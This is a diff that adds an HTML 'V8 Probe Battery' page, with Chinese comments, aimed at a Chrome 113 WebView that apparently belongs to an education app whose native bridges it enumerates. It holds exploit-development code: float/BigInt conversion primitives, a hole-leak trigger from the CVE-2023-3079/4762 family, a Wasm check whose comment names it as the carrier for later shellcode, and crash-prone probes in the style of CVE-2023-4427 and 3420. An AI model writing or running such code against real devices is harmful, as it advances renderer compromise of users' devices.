@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html lang="zh-CN"><head><meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0">
+<title>V8 Probe Battery</title>
+<style>
+body{font-family:monospace;background:#0a0f14;color:#c0d8f0;padding:12px;margin:0;font-size:13px}
+h3{color:#a0c4e8;font-size:15px;margin:10px 0 6px}
+pre{white-space:pre-wrap;word-break:break-all;line-height:1.5;margin:0}
+.ok{color:#9ef07f}.bad{color:#ff7c6e}.warn{color:#ffd37f}.dim{color:#6b8aa8}
+button{margin:6px 6px 6px 0;padding:8px 12px;background:#1e3a5a;color:#c0d8f0;
+border:1px solid #2a6a9e;border-radius:6px;font-family:monospace}
+</style></head><body>
+<h3>V8 Probe Battery（Chrome 113 / WebView）</h3>
+<pre id="log"></pre>
+<script>
+const logEl=document.getElementById('log');
+const R=[]; // 结果表
+function log(m,c){logEl.innerHTML+=`<span class="${c||'dim'}">${m}</span>\n`;logEl.scrollTop=logEl.scrollHeight;}
+function rec(name,status,detail){R.push({name,status,detail});log(`[${status}] ${name} — ${detail||''}`,status==='PASS'?'ok':status==='FAIL'?'bad':'warn');}
+function safe(fn,name){ try{ const r=fn(); rec(name,'PASS',r===undefined?'':String(r)); }catch(e){ rec(name,'FAIL',e&&e.message||String(e)); } }
+
+// ---------- 环境 ----------
+log('== 环境 ==');
+const ua=navigator.userAgent||'';
+log('UA: '+ua);
+const m=ua.match(/Chrome\/(\d+)\.(\d+)\.(\d+)\.(\d+)/);
+const chromeVer=m?m.slice(1).join('.'):'?';
+log('Chrome: '+chromeVer);
+const feats={BigInt:typeof BigInt==='function',Wasm:typeof WebAssembly==='object',
+  SAB:typeof SharedArrayBuffer==='function',Atomics:typeof Atomics==='object',
+  OffscreenCanvas:typeof OffscreenCanvas==='function'};
+log('特性: '+JSON.stringify(feats));
+const bridges={};
+for(const b of ['_eclass','easiClassProxy','easiClassAudio','callJs','callNativeResult']){
+  try{bridges[b]=typeof window[b]!=='undefined';}catch(e){bridges[b]=false;}
+}
+log('桥: '+JSON.stringify(bridges));
+
+// ---------- 基础原语 ----------
+var ab=new ArrayBuffer(8), f64=new Float64Array(ab), b64=new BigInt64Array(ab);
+function ftoi(f){f64[0]=f;return b64[0];}
+function itof(i){b64[0]=i;return f64[0];}
+safe(()=>{f64[0]=1.1;return '0x'+b64[0].toString(16);},'ftoi(1.1)');
+safe(()=>{b64[0]=0x3ff199999999999an;return f64[0];},'itof(1.1)');
+
+// ---------- T1: CVE-2023-3079 / 4762 家族 —— hole 泄露 ----------
+function set_keyed_prop(a,k,v){a[k]=v;}
+function leak_hole(){
+  for(let i=0;i<10;i++) set_keyed_prop(arguments,'foo',1);
+  set_keyed_prop([],0,1);
+  set_keyed_prop(arguments,arguments.length,1);
+  return arguments[arguments.length+1];
+}
+safe(()=>{
+  const h=leak_hole();
+  const t=typeof h;
+  let n; try{n=Number(h);}catch(e){n='throw';}
+  return `typeof=${t} Number=${n} isUndefined=${h===undefined}`;
+},'T1 hole 泄露(3079/4762 家族)');
+
+// ---------- T2: Wasm 可用性（后续 shellcode 载体） ----------
+safe(()=>{
+  const bytes=new Uint8Array([0,97,115,109,1,0,0,0,1,5,1,96,0,1,127,3,2,1,0,7,7,1,3,114,117,110,0,0,10,6,1,4,0,65,42,11]);
+  const mod=new WebAssembly.Module(bytes);
+  const inst=new WebAssembly.Instance(mod,{});
+  return 'run()='+inst.exports.run();
+},'Wasm 编译执行');
+
+// ---------- 危险探针（点按钮再跑，可能崩渲染进程） ----------
+function risky(){
+  log('== 危险探针开始（可能崩溃页面）==');
+  // T3: CVE-2023-4427 风格：for-in 缓存长度与对象变更
+  safe(()=>{
+    const o1={a:1}, o2={a:2,b:3}, o3={a:4,b:5,c:6};
+    function trigger(cb){ for(let k in o2){ cb(); } }
+    for(let i=0;i<20000;i++) trigger(()=>{});
+    let t0=performance.now();
+    for(let i=0;i<200;i++){
+      trigger(()=>{ o3.c=1.1; for(let k in o1){} });
+    }
+    return '200 轮无异常, '+(performance.now()-t0).toFixed(0)+'ms';
+  },'T3 4427 风格 for-in OOB 探针');
+
+  // T4: CVE-2023-3420 风格：类型混淆探测（小规模）
+  safe(()=>{
+    class B{}
+    const arr=[];
+    for(let i=0;i<1000;i++) arr.push(new B());
+    let n=0;
+    for(let i=0;i<20000;i++){ const x=arr[i%1000]; if(typeof x!=='object') n++; }
+    return '异常类型计数='+n;
+  },'T4 3420 风格类型混淆探针');
+
+  // 汇总
+  log('== 汇总 ==');
+  const pre=document.createElement('pre');
+  pre.textContent=R.map(r=>`${r.status.padEnd(5)} ${r.name} ${r.detail?'| '+r.detail:''}`).join('\n');
+  document.body.appendChild(pre);
+}
+window.__risky=risky;
+const btn=document.createElement('button');
+btn.textContent='跑危险探针（可能崩页面）';
+btn.onclick=risky;
+document.body.appendChild(btn);
+const copy=document.createElement('button');
+copy.textContent='复制全部结果';
+copy.onclick=async()=>{
+  const txt=logEl.innerText+'\n\n'+R.map(r=>`${r.status}\t${r.name}\t${r.detail||''}`).join('\n');
+  try{await navigator.clipboard.writeText(txt);copy.textContent='已复制';}
+  catch(e){const ta=document.createElement('textarea');ta.value=txt;document.body.appendChild(ta);ta.select();document.execCommand('copy');copy.textContent='已复制(旧式)';}
+};
+document.body.appendChild(copy);
+</script></body></html>
